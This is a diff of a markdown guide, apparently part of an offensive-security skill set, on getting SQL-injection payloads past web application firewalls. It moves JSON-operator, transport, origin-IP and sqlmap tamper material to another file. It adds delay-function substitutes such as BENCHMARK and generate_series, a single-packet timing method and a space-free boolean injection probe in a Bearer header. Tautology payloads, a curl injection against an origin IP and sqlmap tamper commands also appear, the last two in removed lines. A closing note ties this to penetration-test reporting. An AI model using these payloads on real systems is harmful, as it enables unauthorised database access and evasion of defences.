@@ -59,46 +59,29 @@ whitespace          -> ' OR(1)=(1)
 ' OR 1=1-- -      ' OR 1=1#      ' OR 1=1/*      ' OR '1'='1
 ```
 
-## 7. JSON-based bypass (Claroty Team82, 2022 — still effective)
+## 7. Transport and WAF-parser bypasses (canonical copy in `godmode-waf-bypass`)
 
-Many signature WAFs don't parse DB JSON operators; the DB does:
+JSON-in-SQL expressions (Team82), sqlmap tamper selection, chunked and HTTP/2 transport, request-body inspection
+limits (oversize/padding), multipart and charset confusion, parameter pollution and origin-IP discovery are kept in
+one place: [`godmode-waf-bypass/bypasses.md`](../godmode-waf-bypass/bypasses.md) and its arsenal. They apply to
+SQLi unchanged; this file keeps only SQL-syntax techniques.
 
-```sql
--- PostgreSQL/MySQL JSON operators the WAF may not normalize
-' OR '1'='1'||'{"a":"b"}'::jsonb ? 'a'-- -
--- wrap the payload so the SQL keyword sits inside JSON syntax
-'{"$where":"1==1"}'
--- PostgreSQL ->, ->>, @>, #> operators in the injected expression
+## 8. Timing when `SLEEP` / `WAITFOR` / `pg_sleep` are blocked
+
+| Defeats | Technique |
+|---|---|
+| keyword rules on delay functions | heavy computation instead of sleep: MySQL `BENCHMARK(5000000,MD5(1))`, PostgreSQL `generate_series` count, SQLite recursive CTE (arsenal.md section 2) |
+| any timing rule, or jitter | single-packet pair ordering (Burp single-packet attack / Turbo Intruder): about 200 µs differences detectable (Kettle, PortSwigger, 2024-08-07) |
+| no page diff and no timing | conditional-error oracle per DBMS (arsenal.md section 4) |
+
+## 9. Restricted-charset sinks (headers, tokens, fixed-width scanners)
+
+```text
+/**/ in place of spaces where the sink stops at whitespace (FortiWeb read the token with sscanf "%128s")
+Authorization: Bearer AAAAAA'or'1'='1          # boolean probe with no spaces (200 vs 401), watchTowr 2025-07-11
 ```
-
-## 8. HTTP-layer tricks (get the payload past the WAF, not the parser)
-
-- **Parameter pollution:** `?id=1&id=' OR 1=1-- -` — backend takes the last/first; WAF may inspect the other. (See `godmode-parameter-pollution`.)
-- **Chunked transfer-encoding / content-type confusion** so the WAF doesn't reassemble the body.
-- **Oversized body / junk padding** before the payload to exceed WAF inspection limits.
-- **HTTP/2 → HTTP/1 desync** to smuggle the payload past the front-end WAF (see `godmode-request-smuggling`).
-- **Alternate content-types:** send the param as JSON when the WAF only models form bodies, or vice-versa.
-
-## 9. Origin-IP discovery (bypass the WAF entirely)
-
-If the WAF is a cloud front (Cloudflare/Akamai/etc.), find the origin and hit it directly:
-```bash
-# historical DNS, cert transparency, SSRF leaks, favicon hash, misconfigured Host
-# crt.sh, securitytrails, shodan 'ssl.cert.subject.CN', untrusted vhost on origin IP
-curl -H 'Host: target.com' https://<origin-ip>/vuln?id=' OR 1=1-- -
-```
-
-## 10. sqlmap tamper scripts (automation)
-
-```bash
-sqlmap -r req.txt --tamper=space2comment,between,randomcase,charencode
-# common sets by WAF behaviour:
-#  spacing WAF:     space2comment,space2dash,space2mysqlblank
-#  keyword WAF:     randomcase,versionedkeywords,versionedmorekeywords (MySQL)
-#  = / quotes:      between,equaltolike,apostrophemask,charencode,charunicodeencode
-#  generic:         modsecurityversioned,modsecurityzeroversioned
-sqlmap -r req.txt --list-tampers    # see all
-```
+Keep the payload under the sink's length cap (128 chars there). Quote-free forms: hex literals `0x61646d696e`,
+`CHAR(...)`, `CHR(...)||CHR(...)` (section 4).
 
 ## Detection note (for the report)
 Each bypass leaves tells: comment/encoding density, repeated near-identical requests (blind), `information_schema` access from the app account, origin-direct traffic skipping the WAF, and timing spikes. Tie the chosen bypass to what the client's WAF/monitoring did or didn't catch — the bypass working silently *is* the finding.
